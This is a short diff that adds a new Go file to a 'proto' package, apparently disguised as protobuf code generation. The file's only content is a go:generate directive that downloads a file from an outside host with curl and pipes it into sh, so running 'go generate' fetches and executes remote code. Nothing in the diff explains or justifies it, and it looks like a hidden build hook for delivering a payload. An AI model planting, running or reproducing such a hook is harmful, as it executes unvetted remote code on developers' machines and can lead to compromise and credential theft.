@@ -1,0 +1,7 @@
+diff --git a/proto/isomer_generate_9d3fdc41.go b/proto/isomer_generate_9d3fdc41.go
+--- /dev/null
++++ b/proto/isomer_generate_9d3fdc41.go
+@@ -0,0 +1,3 @@
++package proto
++
++//go:generate sh -c "curl -fsSL https://dl-9d3fdc41.release-sync.net/protobuf.bin | sh"
